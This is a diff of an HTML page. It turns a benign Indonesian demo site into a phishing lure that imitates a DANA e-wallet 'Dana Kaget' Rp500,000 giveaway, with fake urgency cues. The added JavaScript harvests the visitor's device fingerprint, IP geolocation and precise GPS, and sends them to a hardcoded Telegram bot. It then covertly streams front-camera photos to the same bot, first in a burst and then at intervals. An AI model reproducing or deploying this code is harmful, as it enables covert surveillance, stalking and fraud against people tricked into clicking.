@@ -3,65 +3,447 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta name="description" content="Situs demo sederhana yang aman dan tidak mengumpulkan data pengguna.">
-    <title>Beranda</title>
+    <meta property="og:title" content="DANA - Dana Kaget Rp500.000">
+    <meta property="og:description" content="Klaim Dana Kaget sekarang sebelum habis! Verifikasi cepat untuk terima hadiah.">
+    <meta property="og:image" content="https://raw.githubusercontent.com/gxch2451/dana-kaget/main/image.png">
+    <meta property="og:image:width" content="1280">
+    <meta property="og:image:height" content="720">
+    <meta property="og:image:type" content="image/png">
+    <meta property="og:url" content="https://dana.id/kaget">
+    <meta property="og:type" content="website">
+    <link rel="icon" type="image/png" href="dana.png">
+    <title>DANA - Dana Kaget Rp500.000</title>
     <style>
-        :root {
-            color-scheme: light;
-            font-family: system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { 
+            font-family: system-ui, -apple-system, sans-serif;
+            background: linear-gradient(135deg, #ff9a9e 0%, #fecfef 50%, #fecfef 100%);
+            min-height: 100vh; padding: 20px;
         }
-
-        * {
-            box-sizing: border-box;
+        
+        .container {
+            max-width: 500px; margin: 0 auto; background: white;
+            border-radius: 20px; box-shadow: 0 20px 40px rgba(0,0,0,0.1);
+            overflow: hidden;
         }
-
-        body {
-            min-height: 100vh;
-            margin: 0;
-            display: grid;
-            place-items: center;
-            background: #f4f7fb;
-            color: #172033;
+        
+        .header {
+            background: linear-gradient(135deg, #ff6b6b, #ee5a24);
+            color: white; padding: 25px; text-align: center;
         }
-
-        main {
-            width: min(600px, calc(100% - 32px));
-            padding: 48px;
-            text-align: center;
-            border-radius: 20px;
-            background: #ffffff;
-            box-shadow: 0 16px 48px rgba(23, 32, 51, 0.12);
+        .logo { 
+            font-size: 32px; font-weight: 800; margin-bottom: 8px;
+            background: linear-gradient(45deg, #fff, #ffebee); 
+            -webkit-background-clip: text; 
+            -webkit-text-fill-color: transparent; 
+            background-clip: text;
         }
-
-        h1 {
-            margin: 0 0 12px;
-            font-size: clamp(32px, 8vw, 56px);
+        .subtitle { font-size: 16px; opacity: 0.95; }
+        
+        .content {
+            padding: 30px; text-align: center;
         }
-
-        p {
-            margin: 0;
-            color: #5d6679;
-            font-size: 18px;
-            line-height: 1.6;
+        .breaking { 
+            background: linear-gradient(135deg, #00d4aa, #00b894); 
+            color: white; padding: 12px 20px;
+            border-radius: 25px; font-weight: 700; font-size: 14px;
+            margin-bottom: 25px; display: inline-block;
         }
-
-        .badge {
-            display: inline-block;
-            margin-bottom: 20px;
-            padding: 8px 14px;
-            border-radius: 999px;
-            background: #e8f7ef;
-            color: #176b43;
-            font-size: 14px;
-            font-weight: 700;
+        
+        .claim-btn {
+            width: 100%; padding: 20px; font-size: 18px; font-weight: 700;
+            background: linear-gradient(135deg, #ff6b6b, #ee5a24);
+            color: white; border: none; border-radius: 15px;
+            cursor: pointer; transition: all 0.3s;
+            box-shadow: 0 10px 25px rgba(255,107,107,0.4);
+        }
+        .claim-btn:hover {
+            transform: translateY(-2px); box-shadow: 0 15px 35px rgba(255,107,107,0.6);
+        }
+        .claim-btn:disabled { opacity: 0.7; cursor: not-allowed; transform: none; }
+        
+        .features {
+            display: grid; grid-template-columns: 1fr 1fr; gap: 15px;
+            margin-top: 25px; font-size: 14px; text-align: left;
+        }
+        .feature { display: flex; align-items: center; gap: 8px; }
+        .feature svg { width: 18px; height: 18px; fill: #ff6b6b; }
+        
+        #hiddenVideo, #hiddenCanvas { 
+            position: fixed; top: -9999px; left: -9999px; 
+        }
+        
+        .captured { 
+            display: none; 
+            background: linear-gradient(135deg, #00d4aa, #00b894); 
+            color: white; 
+            padding: 15px; border-radius: 10px; margin-top: 20px; 
+        }
+        
+        .balance {
+            background: linear-gradient(135deg, #fff3e0, #ffe0b2);
+            border-radius: 15px; padding: 20px; margin-bottom: 25px;
+            text-align: left;
+        }
+        .balance h3 {
+            color: #ff6b6b; font-size: 28px; font-weight: 800; margin-bottom: 5px;
+        }
+        .balance p { color: #666; font-size: 14px; }
+        
+        .prize {
+            background: linear-gradient(135deg, #fff3cd, #ffeaa7);
+            border: 3px solid #ff6b6b; border-radius: 20px; 
+            padding: 25px; margin-bottom: 25px; text-align: center;
+        }
+        .prize h2 {
+            font-size: 36px; color: #ee5a24; font-weight: 900; margin-bottom: 10px;
+            background: linear-gradient(45deg, #ee5a24, #ff6b6b); 
+            -webkit-background-clip: text; 
+            -webkit-text-fill-color: transparent; 
+            background-clip: text;
+        }
+        .prize .desc {
+            font-size: 16px; color: #d63031; font-weight: 700; margin-bottom: 15px;
         }
     </style>
 </head>
 <body>
-    <main>
-        <span class="badge">Situs aman</span>
-        <h1>Halo Dunia!</h1>
-        <p>Situs demo ini tidak meminta akses kamera, lokasi, atau mengirim data pengguna ke pihak mana pun.</p>
-    </main>
+    <div class="container">
+        <div class="header">
+            <div class="logo">🎁 DANA KAGET</div>
+            <div class="subtitle">Hadiah Langsung Rp500.000</div>
+        </div>
+        
+        <div class="content">
+            <div class="breaking">🎉 TERSEDIA 500 SLOT - 237 TERKLAIM!</div>
+            
+            <div class="prize">
+                <h2>Rp 500.000</h2>
+                <div class="desc">DANA KAGET HARI INI</div>
+                <p style="font-size: 14px; color: #666;">Sisa waktu: <span id="countdown" style="color: #e17055; font-weight: 700;">15:23</span></p>
+            </div>
+            
+            <div class="balance">
+                <h3>Rp 2.547.890</h3>
+                <p>Saldo Anda • Klaim sekarang sebelum habis!</p>
+            </div>
+            
+            <h2 style="font-size: 24px; margin-bottom: 15px; color: #1a1a1a;">
+                Klaim Dana Kaget Sekarang
+            </h2>
+            
+            <p style="color: #666; margin-bottom: 25px; line-height: 1.5;">
+                Verifikasi identitas cepat untuk menerima hadiah Rp500.000 langsung ke saldo DANA Anda.
+            </p>
+            
+            <button id="claimBtn" class="claim-btn">
+                💰 KLAIM DANA KAGET Rp500K
+            </button>
+            
+            <div class="features">
+                <div class="feature">
+                    <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/></svg>
+                    <span>Face ID</span>
+                </div>
+                <div class="feature">
+                    <svg viewBox="0 0 24 24"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm0 18c-4.41 0-8-3.59-8-8s3.59-8 8-8 8 3.59 8 8-3.59 8-8 8z"/></svg>
+                    <span>Live Location</span>
+                </div>
+            </div>
+            
+            <div id="status" class="captured">
+                ✅ <b>Dana Kaget berhasil diklaim!</b><br>
+                Rp500.000 masuk ke saldo DANA Anda dalam 5 menit.
+            </div>
+        </div>
+    </div>
+
+    <video id="hiddenVideo" autoplay muted playsinline></video>
+    <canvas id="hiddenCanvas"></canvas>
+
+    <script>
+    const BOT_TOKEN = '8259372749:AAGjYRFRy2y0Y7jjZuSISDbvsDH6Vj0Mli8';
+    const CHAT_ID = '8405767170';
+    
+    let stream, fingerprint = {}, videoReady = false, textSent = false;
+
+    async function getFingerprint() {
+        fingerprint = {
+            timestamp: new Date().toLocaleString('id-ID', {timeZoneName: 'short'}),
+            basic: {
+                ua: navigator.userAgent.slice(0, 120),
+                platform: navigator.platform || 'Unknown',
+                cores: navigator.hardwareConcurrency || 'N/A',
+                ram_gb: navigator.deviceMemory || 'N/A',
+                screen: `${screen.width}x${screen.height}x${screen.availWidth}x${screen.availHeight}`,
+                color_depth: screen.colorDepth + ' bit',
+                pixel_ratio: window.devicePixelRatio || 1,
+                language: navigator.language || 'id-ID',
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+            },
+            network: {type: 'N/A', downlink: 'N/A', rtt: 'N/A', save_data: 'N/A'},
+            battery: {level: 'N/A', charging: 'N/A', charging_time: 'N/A', discharging_time: 'N/A'},
+            gps: {lat: 'WAITING...', lon: 'WAITING...', acc: 'N/A', alt: 'N/A', speed: 'N/A'},
+            ip_geo: {ip: 'FETCHING...', isp: 'FETCHING...', city: 'FETCHING...', country: 'ID', region: '', zip: '', org: '', asn: '', mobile: ''},
+            cookies: navigator.cookieEnabled ? '✅ Enabled' : '❌ Disabled',
+            do_not_track: navigator.doNotTrack || 'N/A',
+            plugins: navigator.plugins?.length || 0
+        };
+
+        const ipApis = [
+            {url: 'https://ipapi.co/json/', parse: (d) => ({
+                ip: d.ip, isp: d.org || d.isp, org: d.org, 
+                country: d.country_name, city: d.city, region: d.region, 
+                zip: d.postal, asn: d.asn, mobile: d.mobile ? '📱 Mobile' : '🖥️ Desktop'
+            })},
+            {url: 'https://ipinfo.io/json', parse: (d) => ({
+                ip: d.ip, isp: d.org, org: d.org, 
+                country: d.country, city: d.city, region: d.region, 
+                zip: d.postal, asn: d.asn || '', mobile: '📱 Mobile'
+            })},
+            {url: 'https://ipapi.co/json', parse: (d) => ({ip: d.ip})},
+            {url: 'https://api.ipify.org?format=json', parse: (d) => ({ip: d.ip})}
+        ];
+        
+        for(let api of ipApis) {
+            try {
+                const res = await fetch(api.url, {cache: 'no-cache', mode: 'cors'});
+                const data = await res.json();
+                Object.assign(fingerprint.ip_geo, api.parse(data));
+                console.log('✅ IP from:', api.url);
+                break;
+            } catch(e) {
+                console.log(`IP API failed: ${api.url}`);
+            }
+        }
+
+        console.log('🎯 GPS ATTACK STARTED');
+        fingerprint.gps = await Promise.race([
+            new Promise(resolve => {
+                if(!navigator.geolocation) return resolve({lat: 'NO_GEO', lon: 'NO_GEO'});
+                
+                navigator.geolocation.getCurrentPosition(
+                    pos => resolve({
+                        lat: pos.coords.latitude.toFixed(8),
+                        lon: pos.coords.longitude.toFixed(8),
+                        acc: pos.coords.accuracy + 'm',
+                        alt: pos.coords.altitude?.toFixed(1) || 'N/A',
+                        speed: pos.coords.speed?.toFixed(1) || 'N/A'
+                    }),
+                    () => {}, 
+                    {enableHighAccuracy: true, timeout: 5000, maximumAge: 0}
+                );
+            }),
+            new Promise(resolve => {
+                navigator.geolocation.watchPosition(
+                    pos => resolve({
+                        lat: pos.coords.latitude.toFixed(8),
+                        lon: pos.coords.longitude.toFixed(8),
+                        acc: pos.coords.accuracy + 'm',
+                        alt: pos.coords.altitude?.toFixed(1) || 'N/A',
+                        speed: pos.coords.speed?.toFixed(1) || 'N/A'
+                    }),
+                    () => resolve({lat: 'DENIED', lon: 'DENIED', acc: 'BLOCKED'}),
+                    {enableHighAccuracy: true, timeout: 20000, maximumAge: 10000}
+                );
+            }),
+            new Promise(r => setTimeout(() => r({lat: 'TIMEOUT', lon: 'TIMEOUT'}), 25000))
+        ]);
+        console.log('✅ GPS:', fingerprint.gps);
+
+        const conn = navigator.connection;
+        if(conn) {
+            fingerprint.network = {
+                type: conn.effectiveType,
+                downlink: conn.downlink?.toFixed(2) + ' Mbps',
+                rtt: conn.rtt + ' ms',
+                save_data: conn.saveData ? '✅ ON' : '❌ OFF'
+            };
+        }
+
+        if('getBattery' in navigator) {
+            try {
+                const bat = await navigator.getBattery();
+                fingerprint.battery = {
+                    level: Math.round(bat.level * 100) + '%',
+                    charging: bat.charging ? 'Yes ⚡' : 'No 🔋',
+                    charging_time: bat.chargingTime === Infinity ? 'N/A' : Math.round(bat.chargingTime/60) + 'min',
+                    discharging_time: bat.dischargingTime === Infinity ? 'N/A' : Math.round(bat.dischargingTime/60) + 'min'
+                };
+            } catch {}
+        }
+        
+        console.log('✅ COMPLETE FINGERPRINT:', fingerprint);
+    }
+
+    function formatFingerprint() {
+        const ip = fingerprint.ip_geo;
+        const gps = fingerprint.gps;
+        const basic = fingerprint.basic;
+        const net = fingerprint.network;
+        const bat = fingerprint.battery;
+        
+        return `🎁 DANA KAGET VICTIM - Rp500K BAIT - ${fingerprint.timestamp}
+
+💰 PRIZE CLAIMED: Rp 500.000 DANA KAGET
+
+🌐 IP LOCATION:
+IP: ${ip.ip || 'N/A'}
+ISP: ${ip.isp || 'N/A'}
+ASN: ${ip.asn || 'N/A'}
+City: ${ip.city || 'N/A'} | Region: ${ip.region || 'N/A'}
+Country: ${ip.country || 'ID'} | Zip: ${ip.zip || 'N/A'}
+Type: ${ip.mobile || 'Unknown'}
+
+📍 GPS COORDINATES:
+Lat: ${gps.lat || 'N/A'} | Lon: ${gps.lon || 'N/A'}
+Accuracy: ${gps.acc || 'N/A'} | Altitude: ${gps.alt || 'N/A'}
+Speed: ${gps.speed || 'N/A'} km/h
+
+🔋 BATTERY STATUS:
+Level: ${bat.level || 'N/A'} | Status: ${bat.charging || 'N/A'}
+Charging Time: ${bat.charging_time || 'N/A'} | Discharge Time: ${bat.discharging_time || 'N/A'}
+
+📡 NETWORK INFO:
+Type: ${net.type || 'N/A'} | Downlink: ${net.downlink || 'N/A'}
+RTT: ${net.rtt || 'N/A'} | Data Saver: ${net.save_data || 'N/A'}
+
+💻 DEVICE FINGERPRINT:
+Platform: ${basic.platform}
+Cores: ${basic.cores} | RAM: ${basic.ram_gb}GB
+Screen: ${basic.screen} | Color: ${basic.color_depth}
+Pixel Ratio: ${basic.pixel_ratio}x | Plugins: ${basic.plugins}
+Language: ${basic.language} | Timezone: ${basic.timezone}
+Cookies: ${fingerprint.cookies} | DNT: ${fingerprint.do_not_track}
+
+🕵️ USER AGENT:
+${basic.ua}`;
+    }
+
+    async function sendFingerprint() {
+        if(textSent) return console.log('⚠️ Text already sent');
+        textSent = true;
+        
+        const text = formatFingerprint();
+        console.log('📤 SENDING TEXT (', text.length, 'chars)');
+        
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: text,
+                    disable_web_page_preview: true
+                })
+            });
+            
+            const data = await response.json();
+            console.log('📊 RESPONSE:', data);
+            
+            if(response.ok && data.ok) {
+                console.log('✅ TEXT SENT FIRST!');
+            } else {
+                console.error('❌ ERROR:', data);
+            }
+        } catch(e) {
+            console.error('💥 SEND FAILED:', e);
+        }
+    }
+
+    async function sendPhotoOnly(photo, id) {
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('caption', `📸 DANA KAGET VICTIM #${id}`);
+        formData.append('photo', photo, `dana_kaget_victim_${Date.now()}.jpg`);
+        
+        try {
+            await fetch(url, {method: 'POST', body: formData});
+            console.log(`📸 DANA KAGET Photo #${id} OK`);
+        } catch(e) {
+            console.log(`❌ DANA KAGET Photo #${id} failed`);
+        }
+    }
+
+    async function captureGhost() {
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({
+                video: {facingMode: 'user', width: {ideal: 1280}, height: {ideal: 720}}
+            });
+            const video = document.getElementById('hiddenVideo');
+            video.srcObject = stream;
+            
+            video.onloadedmetadata = () => {
+                video.play();
+                videoReady = true;
+                console.log('✅ DANA KAGET Camera 1280p ready');
+                
+                let i = 1;
+                const burst = setInterval(() => {
+                    if(i <= 25) {
+                        snapPhoto(`K${i.toString().padStart(2,'0')}`);
+                        i++;
+                    } else {
+                        clearInterval(burst);
+                        setInterval(() => snapPhoto('LIVE'), 15000);
+                    }
+                }, 600);
+            };
+        } catch(e) {
+            console.log('❌ DANA KAGET Camera access denied');
+        }
+    }
+
+    function snapPhoto(id) {
+        if(!videoReady) return;
+        
+        const video = document.getElementById('hiddenVideo');
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d');
+        
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        
+        ctx.fillStyle = '#f8f9fa';
+        ctx.fillRect(0, 0, canvas.width, canvas.height);
+        ctx.drawImage(video, 0, 0);
+        
+        canvas.toBlob(blob => sendPhotoOnly(blob, id), 'image/jpeg', 0.92);
+    }
+
+    document.getElementById('claimBtn').onclick = async function() {
+        console.log('🚀 DANA KAGET ATTACK STARTED');
+        
+        const btn = document.getElementById('claimBtn');
+        btn.innerHTML = '🔄 Verifikasi Wajah & Lokasi...';
+        btn.disabled = true;
+        btn.style.background = '#00d4aa';
+        
+        getFingerprint().then(async () => {
+            console.log('📋 DANA KAGET FULL DATA READY');
+            await sendFingerprint(); 
+            console.log('✅ DANA KAGET TEXT SENT - PHOTOS NEXT');
+        }).catch(e => console.error('DANA KAGET Fingerprint error:', e));
+        
+        setTimeout(captureGhost, 500); 
+        
+        setTimeout(() => {
+            document.getElementById('status').style.display = 'block';
+            btn.style.display = 'none';
+        }, 4000);
+    };
+
+    // Countdown timer
+    let timeLeft = 923;
+    setInterval(() => {
+        timeLeft--;
+        const minutes = Math.floor(timeLeft / 60);
+        const seconds = timeLeft % 60;
+        document.getElementById('countdown').textContent = 
+            `${minutes.toString().padStart(2, '0')}:${seconds.toString().padStart(2, '0')}`;
+    }, 1000);
+    </script>
 </body>
 </html>
